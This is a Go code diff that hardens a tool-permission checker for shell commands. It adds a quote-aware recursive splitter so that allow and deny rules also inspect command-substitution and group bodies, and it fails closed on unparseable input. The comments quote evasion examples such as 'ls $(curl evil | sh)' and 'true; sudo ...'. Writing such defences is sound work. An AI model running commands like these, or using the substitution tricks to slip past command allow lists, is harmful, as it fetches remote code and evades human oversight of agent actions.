@@ -219,8 +219,11 @@ func (pc *PolicyChecker) matches(entry config.ToolEntry, toolName string, args s
 // matchesAllow applies allow-list matching. For run_command a regex rule must
 // match every shell segment of the command, not just the raw text, so an
 // anchored rule such as ^ls cannot be stretched into "ls; curl evil | sh" by
-// appending a command tail. Segments are the same units matchesDeny inspects.
-// For other tools (MCP) the rule is matched against the raw JSON args.
+// appending a command tail, or into "ls $(curl evil | sh)" by hiding the
+// payload in a command substitution. Segments are the same units matchesDeny
+// inspects, so the allow and deny sides cannot drift apart. A command the
+// splitter cannot decompose fails closed. For other tools (MCP) the rule is
+// matched against the raw JSON args.
 func (pc *PolicyChecker) matchesAllow(entry config.ToolEntry, toolName string, args string) bool {
 	return pc.matches(entry, toolName, args, func(command string, _ []string, rawArgs string) bool {
 		re := pc.lookup(entry.Regex)
@@ -231,10 +234,11 @@ func (pc *PolicyChecker) matchesAllow(entry config.ToolEntry, toolName string, a
 			return re.MatchString(rawArgs)
 		}
 		// A rule must cover the whole command line: every segment has to be
-		// allowed on its own. A command with no recognisable segment (empty
-		// string) fails closed.
-		segments := splitShellSegments(command)
-		if len(segments) == 0 {
+		// allowed on its own, including the command text of any substitution.
+		// A command with no recognisable segment (empty string) or one that
+		// could not be split with confidence fails closed.
+		segments, ok := splitShellSegmentsChecked(command)
+		if !ok || len(segments) == 0 {
 			return false
 		}
 		for _, segment := range segments {
@@ -248,7 +252,9 @@ func (pc *PolicyChecker) matchesAllow(entry config.ToolEntry, toolName string, a
 
 // matchesDeny applies deny-list matching against the raw command plus shell
 // separator segments and individual tokens, so deny rules cannot be evaded by
-// prefixing innocuous commands ("true; sudo ...") or quoting tricks.
+// prefixing innocuous commands ("true; sudo ..."), by quoting tricks, or by
+// hiding the payload in a command substitution ("ls $(sudo ...)"), whose
+// command text the splitter reports as its own segments.
 func (pc *PolicyChecker) matchesDeny(entry config.ToolEntry, toolName string, args string) bool {
 	return pc.matches(entry, toolName, args, func(command string, parts []string, rawArgs string) bool {
 		re := pc.lookup(entry.Regex)
@@ -280,20 +286,253 @@ func (pc *PolicyChecker) matchesDeny(entry config.ToolEntry, toolName string, ar
 	})
 }
 
-// splitShellSegments splits a command line on shell list separators
-// (;, |, &, and newlines), including their doubled forms, trimming whitespace.
+// maxSubstitutionDepth bounds how far the splitter descends into nested command
+// substitutions. Deeper nesting is reported as unparseable instead of risking
+// an unbounded walk that could hide a payload.
+const maxSubstitutionDepth = 8
+
+// splitShellSegments lists the shell command segments of command: the outer
+// command split on list separators (;, |, &, newlines) plus, for every command
+// substitution in it ($(...), `...`, the process substitutions <(...) and
+// >(...), and ( ... ) group syntax at command position), the segments of the
+// substituted command text, recursively. A substituted command's segments are
+// emitted directly after the outer segment that contains it, so a rule sees the
+// command as written and the payload it would run.
+//
+// The scan is quote aware. A separator, paren or substitution marker inside
+// single quotes is data; inside double quotes only the constructs a real shell
+// still processes are special ($(...) and `...`; <(...) stays literal text).
+// An escaped character is always data. Redirections (>, <, 2>) are deliberately
+// not split out: a redirect target is not a command, so splitting on it would
+// only add noise to allow matching.
+//
+// When the command cannot be decomposed with confidence (unclosed, or too
+// deeply nested, substitution or group) the segments found so far are still
+// returned so deny rules keep seeing the text. Callers that must fail closed
+// use splitShellSegmentsChecked.
 func splitShellSegments(command string) []string {
-	segments := strings.FieldsFunc(command, func(r rune) bool {
-		return r == ';' || r == '|' || r == '&' || r == '\n'
-	})
-	var out []string
-	for _, s := range segments {
-		s = strings.TrimSpace(s)
-		if s != "" {
-			out = append(out, s)
+	segments, _ := splitShellSegmentsChecked(command)
+	return segments
+}
+
+// splitShellSegmentsChecked is splitShellSegments with a confidence report: ok
+// is false when the command was not decomposed fully, which allows callers to
+// treat an unparseable command conservatively instead of trusting the segments.
+func splitShellSegmentsChecked(command string) ([]string, bool) {
+	return scanShellSegments(command, 0)
+}
+
+// scanShellSegments is the recursive worker behind splitShellSegmentsChecked.
+// depth is the current substitution nesting level.
+func scanShellSegments(src string, depth int) ([]string, bool) {
+	if depth > maxSubstitutionDepth {
+		// Too deep to follow: report the text as one opaque segment and mark the
+		// decomposition untrustworthy so allow matching refuses it.
+		if trimmed := strings.TrimSpace(src); trimmed != "" {
+			return []string{trimmed}, false
+		}
+		return nil, false
+	}
+
+	var (
+		out      []string // finished segments, in command order
+		inner    []string // segments of substitutions found in the current segment
+		cur      strings.Builder
+		ok       = true
+		inSingle bool
+		inDouble bool
+	)
+
+	// flush closes the current outer segment and appends the segments of the
+	// substitutions it contained right after it.
+	flush := func() {
+		segment := strings.TrimSpace(cur.String())
+		cur.Reset()
+		if segment != "" {
+			out = append(out, segment)
+		}
+		out = append(out, inner...)
+		inner = nil
+	}
+
+	runes := []rune(src)
+	for i := 0; i < len(runes); i++ {
+		r := runes[i]
+
+		// A backslash protects the next character outside single quotes.
+		if r == '\\' && !inSingle && i+1 < len(runes) {
+			cur.WriteRune(r)
+			i++
+			cur.WriteRune(runes[i])
+			continue
+		}
+
+		if inSingle {
+			cur.WriteRune(r)
+			if r == '\'' {
+				inSingle = false
+			}
+			continue
+		}
+
+		if r == '\'' && !inDouble {
+			inSingle = true
+			cur.WriteRune(r)
+			continue
+		}
+
+		if r == '"' {
+			inDouble = !inDouble
+			cur.WriteRune(r)
+			continue
+		}
+
+		// Command substitution. The raw text stays inside the current segment so
+		// the command is still matched as written, and the substituted command is
+		// decomposed into segments of its own.
+		if open, isBacktick, isSub := substitutionAt(runes, i, inDouble); isSub {
+			closeIndex, found := 0, false
+			if isBacktick {
+				closeIndex, found = matchingBacktick(runes, open)
+			} else {
+				closeIndex, found = matchParen(runes, open)
+			}
+			if !found {
+				// Unclosed substitution: keep the whole remainder in this segment so
+				// deny rules still see the text, scan the would-be body on a best
+				// effort basis, and mark the split untrustworthy.
+				cur.WriteString(string(runes[i:]))
+				body, _ := scanShellSegments(string(runes[open+1:]), depth+1)
+				inner = append(inner, body...)
+				ok = false
+				break
+			}
+			cur.WriteString(string(runes[i : closeIndex+1]))
+			body, bodyOK := scanShellSegments(string(runes[open+1:closeIndex]), depth+1)
+			if !bodyOK {
+				ok = false
+			}
+			inner = append(inner, body...)
+			i = closeIndex
+			continue
+		}
+
+		// Group syntax at command position: ( ... ) runs the enclosed text as
+		// commands, so that text is scanned as segments too. It is only
+		// recognised at command position so a function definition
+		// (foo() { ... }), an array assignment (x=(a b)) and a parenthesised
+		// argument keep their previous reading.
+		if r == '(' && !inDouble && strings.TrimSpace(cur.String()) == "" {
+			closeIndex, found := matchParen(runes, i)
+			if !found {
+				cur.WriteString(string(runes[i:]))
+				body, _ := scanShellSegments(string(runes[i+1:]), depth+1)
+				inner = append(inner, body...)
+				ok = false
+				break
+			}
+			cur.WriteString(string(runes[i : closeIndex+1]))
+			body, bodyOK := scanShellSegments(string(runes[i+1:closeIndex]), depth+1)
+			if !bodyOK {
+				ok = false
+			}
+			inner = append(inner, body...)
+			i = closeIndex
+			continue
+		}
+
+		// A top-level list separator ends the current segment.
+		if !inDouble && (r == ';' || r == '|' || r == '&' || r == '\n') {
+			flush()
+			continue
+		}
+
+		cur.WriteRune(r)
+	}
+
+	flush()
+	return out, ok
+}
+
+// substitutionAt reports whether a command substitution opens at index i. open
+// is the index of the rune that starts the body: the backtick itself, or the
+// '(' of $(, <( and >(. Inside double quotes <(...) and >(...) are literal text
+// and are not reported. $((...)) arithmetic expansion is reported as a
+// substitution body too; a rule that does not match the arithmetic expression
+// therefore refuses the call, which is the conservative direction.
+func substitutionAt(runes []rune, i int, inDouble bool) (open int, isBacktick bool, ok bool) {
+	switch runes[i] {
+	case '`':
+		return i, true, true
+	case '$', '<', '>':
+		if inDouble && runes[i] != '$' {
+			return 0, false, false
+		}
+		if i+1 < len(runes) && runes[i+1] == '(' {
+			return i + 1, false, true
 		}
 	}
-	return out
+	return 0, false, false
+}
+
+// matchParen returns the index of the ')' that closes the '(' at open. Quoted
+// text, escaped characters and backtick bodies are skipped so a paren inside
+// them cannot unbalance the count.
+func matchParen(runes []rune, open int) (int, bool) {
+	depth := 0
+	var inSingle, inDouble bool
+	for i := open; i < len(runes); i++ {
+		r := runes[i]
+		if r == '\\' && !inSingle && i+1 < len(runes) {
+			i++
+			continue
+		}
+		if inSingle {
+			if r == '\'' {
+				inSingle = false
+			}
+			continue
+		}
+		if r == '\'' && !inDouble {
+			inSingle = true
+			continue
+		}
+		if r == '"' {
+			inDouble = !inDouble
+			continue
+		}
+		if r == '`' {
+			if closeIndex, closed := matchingBacktick(runes, i); closed {
+				i = closeIndex
+			}
+			continue
+		}
+		switch r {
+		case '(':
+			depth++
+		case ')':
+			depth--
+			if depth == 0 {
+				return i, true
+			}
+		}
+	}
+	return 0, false
+}
+
+// matchingBacktick returns the index of the backtick that closes the one at
+// open, honouring backslash escapes.
+func matchingBacktick(runes []rune, open int) (int, bool) {
+	for i := open + 1; i < len(runes); i++ {
+		if runes[i] == '\\' && i+1 < len(runes) {
+			i++
+			continue
+		}
+		if runes[i] == '`' {
+			return i, true
+		}
+	}
+	return 0, false
 }
 
 func (pc *PolicyChecker) hasDeniedTag(tags []string) bool {
